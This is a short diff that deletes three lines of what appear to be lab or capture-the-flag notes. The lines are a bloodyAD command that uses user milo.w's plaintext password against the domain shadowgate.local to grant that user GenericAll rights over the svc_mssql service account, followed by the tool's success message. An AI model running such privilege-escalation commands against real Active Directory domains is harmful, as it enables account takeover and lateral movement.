@@ -1,3 +1,0 @@
-$ bloodyad --host 10.0.27.87 -d shadowgate.local -u milo.w -p Shadowgate2!2026 add genericAll svc_mssql milo.w
-
-[+] milo.w has now GenericAll on svc_mssql
